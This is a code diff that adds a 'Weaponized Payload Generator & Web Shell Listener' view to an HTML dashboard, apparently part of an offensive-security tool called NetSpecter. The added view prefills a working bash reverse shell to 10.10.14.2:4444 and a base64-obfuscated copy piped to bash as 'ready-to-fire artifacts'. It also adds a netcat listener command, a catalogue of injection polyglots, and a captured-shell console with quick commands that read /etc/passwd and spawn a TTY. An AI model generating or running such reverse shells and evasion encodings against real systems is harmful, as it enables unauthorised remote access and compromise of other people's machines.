@@ -79,6 +79,11 @@
           <span class="nav-icon">📡</span>
           <span class="nav-label">C2 & Lateral Simulator</span>
         </button>
+        <button class="nav-item" data-view="payloads">
+          <span class="nav-icon">🐚</span>
+          <span class="nav-label">Payloads & Shells</span>
+          <span class="badge-counter badge-success" id="sidebar-sessions-badge" style="display: none;">0</span>
+        </button>
       </nav>
 
       <div class="sidebar-footer">
@@ -1145,6 +1150,267 @@ Accept: application/json
                 <tr><td colspan="7" class="text-center py-4 text-muted">Loading defensive footprint catalog...</td></tr>
               </tbody>
             </table>
+          </div>
+        </div>
+      </section>
+
+      <!-- VIEW: WEAPONIZED PAYLOADS & REVERSE SHELLS -->
+      <section class="dashboard-view" id="view-payloads" style="display: none;">
+        <div class="view-header">
+          <div>
+            <h2 class="view-title">🐚 Weaponized Payload Generator & Web Shell Listener</h2>
+            <p class="view-subtitle">Multi-platform reverse shells, evasion encodings, universal polyglots, and live interactive TCP shell console.</p>
+          </div>
+          <div class="header-actions">
+            <button class="btn btn-outline" id="btn-refresh-payloads" onclick="refreshPayloadsWorkspace()">
+              <span class="btn-icon">🔄</span> Refresh State
+            </button>
+          </div>
+        </div>
+
+        <!-- Sub-nav Tabs -->
+        <div class="tab-pills mb-4">
+          <button class="tab-pill active" id="tab-btn-generator" onclick="switchPayloadTab('generator')">⚡ Reverse Shell Generator</button>
+          <button class="tab-pill" id="tab-btn-polyglots" onclick="switchPayloadTab('polyglots')">🎯 Universal Polyglots</button>
+          <button class="tab-pill" id="tab-btn-listener" onclick="switchPayloadTab('listener')">
+            🎧 Live Listener & Sessions <span class="badge badge-success ml-1" id="tab-active-sessions-count" style="display:none;">0</span>
+          </button>
+        </div>
+
+        <!-- TAB 1: REVERSE SHELL GENERATOR STUDIO -->
+        <div id="payload-tab-generator" class="payload-tab-content">
+          <div class="grid-2col mb-4">
+            <!-- Left: Generator Configuration Card -->
+            <div class="glass-panel card-panel">
+              <div class="panel-header">
+                <h3 class="panel-title">⚙️ Payload Parameters</h3>
+                <span class="panel-badge badge-cyan">Weaponized Studio</span>
+              </div>
+              <div class="form-grid">
+                <div class="form-group">
+                  <label class="form-label">Attacker LHOST (IP / Hostname)</label>
+                  <input type="text" class="form-control" id="payload-lhost" value="10.10.14.2">
+                </div>
+                <div class="form-group">
+                  <label class="form-label">Attacker LPORT</label>
+                  <input type="number" class="form-control" id="payload-lport" value="4444" min="1" max="65535">
+                </div>
+                <div class="form-group">
+                  <label class="form-label">Language / Environment</label>
+                  <select class="form-control" id="payload-language" onchange="onPayloadLanguageChange()">
+                    <option value="bash" selected>Bash (Linux / macOS)</option>
+                    <option value="sh">Sh (POSIX)</option>
+                    <option value="powershell">PowerShell (Windows)</option>
+                    <option value="python">Python 3 (Cross-Platform)</option>
+                    <option value="php">PHP</option>
+                    <option value="ruby">Ruby</option>
+                    <option value="perl">Perl</option>
+                    <option value="netcat">Netcat (Traditional & OpenBSD)</option>
+                    <option value="socat">Socat (Full TTY & PTY)</option>
+                    <option value="nodejs">Node.js</option>
+                    <option value="java">Java (Runtime Exec)</option>
+                    <option value="golang">Golang</option>
+                    <option value="awk">Awk</option>
+                    <option value="telnet">Telnet</option>
+                  </select>
+                </div>
+                <div class="form-group">
+                  <label class="form-label">Target OS Platform</label>
+                  <select class="form-control" id="payload-platform">
+                    <option value="linux" selected>Linux</option>
+                    <option value="windows">Windows</option>
+                    <option value="darwin">macOS (Darwin)</option>
+                    <option value="cross_platform">Cross-Platform</option>
+                  </select>
+                </div>
+                <div class="form-group">
+                  <label class="form-label">Connection Type</label>
+                  <select class="form-control" id="payload-type">
+                    <option value="reverse_tcp" selected>Reverse TCP</option>
+                    <option value="reverse_udp">Reverse UDP</option>
+                    <option value="reverse_tls">Reverse TLS / SSL Encrypted</option>
+                  </select>
+                </div>
+                <div class="form-group">
+                  <label class="form-label">Evasion & Obfuscation Encoding</label>
+                  <select class="form-control" id="payload-encoding">
+                    <option value="raw" selected>Raw (Unencoded)</option>
+                    <option value="base64">Base64 Piped Shell (echo ... | base64 -d | sh)</option>
+                    <option value="powershell_base64">PowerShell UTF-16LE (-EncodedCommand)</option>
+                    <option value="url">Single URL-Encoded (%20, etc.)</option>
+                    <option value="double_url">Double URL-Encoded (%2520, etc.)</option>
+                    <option value="hex">Hex-Escaped (\x41\x42...)</option>
+                  </select>
+                </div>
+                <div class="form-group full-width">
+                  <label class="form-label">Shell Binary Override</label>
+                  <input type="text" class="form-control" id="payload-binary" value="/bin/bash">
+                </div>
+              </div>
+              <div class="mt-4 d-flex gap-2">
+                <button class="btn btn-primary" onclick="generateWeaponizedPayload()">
+                  <span class="btn-icon">⚡</span> Generate Payload
+                </button>
+                <button class="btn btn-secondary" onclick="resetPayloadDefaults()">
+                  <span class="btn-icon">↺</span> Reset
+                </button>
+              </div>
+            </div>
+
+            <!-- Right: Generated Output Card -->
+            <div class="glass-panel card-panel">
+              <div class="panel-header">
+                <h3 class="panel-title">📦 Ready-to-Fire Artifacts</h3>
+                <span class="panel-badge badge-green" id="payload-status-badge">Generated</span>
+              </div>
+              
+              <!-- Raw Payload Box -->
+              <div class="payload-box-wrapper mb-3">
+                <div class="d-flex justify-between align-center mb-1">
+                  <label class="code-box-label">Raw Reverse Shell One-Liner:</label>
+                  <button class="btn btn-xs btn-outline" onclick="copyTextFromElement('payload-raw-output')">📋 Copy</button>
+                </div>
+                <pre class="code-box" id="payload-raw-output">bash -i &gt;&amp; /dev/tcp/10.10.14.2/4444 0&gt;&amp;1</pre>
+              </div>
+
+              <!-- Encoded Payload Box -->
+              <div class="payload-box-wrapper mb-3">
+                <div class="d-flex justify-between align-center mb-1">
+                  <label class="code-box-label">Evasion / Obfuscated One-Liner:</label>
+                  <button class="btn btn-xs btn-outline" onclick="copyTextFromElement('payload-encoded-output')">📋 Copy</button>
+                </div>
+                <pre class="code-box" id="payload-encoded-output">echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC4yLzQ0NDQgMD4mMQ==|base64 -d|bash</pre>
+              </div>
+
+              <!-- Matching Listener Command -->
+              <div class="payload-box-wrapper mb-3">
+                <div class="d-flex justify-between align-center mb-1">
+                  <label class="code-box-label">Recommended Host Listener Command:</label>
+                  <button class="btn btn-xs btn-outline" onclick="copyTextFromElement('payload-listener-cmd')">📋 Copy</button>
+                </div>
+                <pre class="code-box listener-box" id="payload-listener-cmd">rlwrap nc -lvnp 4444</pre>
+              </div>
+
+              <!-- Quick Launch on NetSpecter Button -->
+              <div class="p-3 bg-dark-subtle rounded d-flex justify-between align-center">
+                <div>
+                  <div class="font-bold text-cyan">Start Local Background Listener</div>
+                  <div class="text-xs text-muted">Binds an internal NetSpecter TCP listener on the configured port.</div>
+                </div>
+                <button class="btn btn-success btn-sm" onclick="quickStartCurrentListener()">
+                  <span class="btn-icon">🎧</span> Listen on Port <span id="quick-listen-port">4444</span>
+                </button>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- TAB 2: UNIVERSAL POLYGLOTS CATALOG -->
+        <div id="payload-tab-polyglots" class="payload-tab-content" style="display: none;">
+          <div class="glass-panel card-panel mb-4">
+            <div class="panel-header">
+              <h3 class="panel-title">🎯 Battle-Tested Cross-Context Polyglots Catalog</h3>
+              <div class="filter-pills" id="polyglot-category-filters">
+                <button class="filter-pill active" onclick="filterPolyglots('all')">All</button>
+                <button class="filter-pill" onclick="filterPolyglots('xss')">XSS</button>
+                <button class="filter-pill" onclick="filterPolyglots('sqli')">SQLi</button>
+                <button class="filter-pill" onclick="filterPolyglots('cmdi')">CMDi</button>
+                <button class="filter-pill" onclick="filterPolyglots('ssti')">SSTI</button>
+                <button class="filter-pill" onclick="filterPolyglots('lfi')">LFI</button>
+                <button class="filter-pill" onclick="filterPolyglots('xxe')">XXE</button>
+              </div>
+            </div>
+            <div class="polyglots-grid" id="polyglots-grid">
+              <div class="text-muted text-center py-4">Loading universal polyglots...</div>
+            </div>
+          </div>
+        </div>
+
+        <!-- TAB 3: LIVE LISTENER & SHELL CONSOLE -->
+        <div id="payload-tab-listener" class="payload-tab-content" style="display: none;">
+          <div class="grid-2col mb-4">
+            <!-- Left: Active Listeners & Sessions Table -->
+            <div class="glass-panel card-panel">
+              <div class="panel-header">
+                <h3 class="panel-title">🎧 Active TCP Listeners & Reverse Shells</h3>
+                <span class="panel-badge badge-cyan" id="listeners-count-badge">0 Active</span>
+              </div>
+              
+              <!-- Start new listener bar -->
+              <div class="d-flex gap-2 mb-3">
+                <input type="number" class="form-control" id="custom-listener-port" value="4444" placeholder="Port" style="max-width: 120px;">
+                <button class="btn btn-primary" onclick="startCustomListener()">
+                  <span class="btn-icon">▶</span> Start Listener
+                </button>
+                <button class="btn btn-outline" onclick="stopAllListeners()">
+                  <span class="btn-icon">⏹</span> Stop All
+                </button>
+              </div>
+
+              <!-- Active Listeners List -->
+              <div class="active-listeners-list mb-3" id="active-listeners-container">
+                <div class="text-muted text-sm">No TCP listeners currently running.</div>
+              </div>
+
+              <!-- Established Sessions Table -->
+              <h4 class="text-sm font-bold text-muted mb-2 text-uppercase">Captured Shell Sessions</h4>
+              <div class="table-responsive">
+                <table class="data-table" id="shell-sessions-table">
+                  <thead>
+                    <tr>
+                      <th>Session ID</th>
+                      <th>Client Remote Peer</th>
+                      <th>Port</th>
+                      <th>Status</th>
+                      <th>Actions</th>
+                    </tr>
+                  </thead>
+                  <tbody id="shell-sessions-tbody">
+                    <tr><td colspan="5" class="text-center py-3 text-muted">Awaiting incoming reverse shells...</td></tr>
+                  </tbody>
+                </table>
+              </div>
+            </div>
+
+            <!-- Right: Interactive Web SOC Shell Terminal Console -->
+            <div class="glass-panel card-panel terminal-wrapper">
+              <div class="panel-header terminal-header">
+                <div class="d-flex align-center gap-2">
+                  <span class="terminal-dot red"></span>
+                  <span class="terminal-dot yellow"></span>
+                  <span class="terminal-dot green"></span>
+                  <span class="terminal-title" id="terminal-session-label">Console: Disconnected</span>
+                </div>
+                <div class="d-flex gap-1">
+                  <button class="btn btn-xs btn-outline" onclick="clearTerminalScreen()">Clear</button>
+                  <button class="btn btn-xs btn-danger" onclick="terminateActiveSession()">Disconnect</button>
+                </div>
+              </div>
+
+              <!-- Quick Command Shortcuts Bar -->
+              <div class="quick-cmd-bar">
+                <span class="text-xs text-muted mr-1">Quick:</span>
+                <button class="btn-chip" onclick="sendQuickCommand('whoami')">whoami</button>
+                <button class="btn-chip" onclick="sendQuickCommand('id')">id</button>
+                <button class="btn-chip" onclick="sendQuickCommand('uname -a')">uname -a</button>
+                <button class="btn-chip" onclick="sendQuickCommand('ip a || ifconfig')">network</button>
+                <button class="btn-chip" onclick="sendQuickCommand('cat /etc/passwd | head -n 10')">passwd</button>
+                <button class="btn-chip" onclick="sendQuickCommand('python3 -c \'import pty; pty.spawn(\&quot;/bin/bash\&quot;)\'')">Spawn TTY</button>
+              </div>
+
+              <!-- CRT Monospace Terminal Screen -->
+              <div class="terminal-screen" id="terminal-screen-box">
+                <div class="terminal-banner">[NetSpecter Web SOC Interactive Shell Console]</div>
+                <div class="terminal-dim">Select an active shell session above or start a listener to capture connections.</div>
+              </div>
+
+              <!-- Input bar -->
+              <div class="terminal-input-bar">
+                <span class="terminal-prompt" id="terminal-prompt-str">shell&gt;</span>
+                <input type="text" class="terminal-input" id="terminal-cmd-input" placeholder="Enter shell command..." onkeydown="handleTerminalKey(event)">
+                <button class="btn btn-primary btn-sm" onclick="sendTerminalCommand()">Send</button>
+              </div>
+            </div>
           </div>
         </div>
       </section>
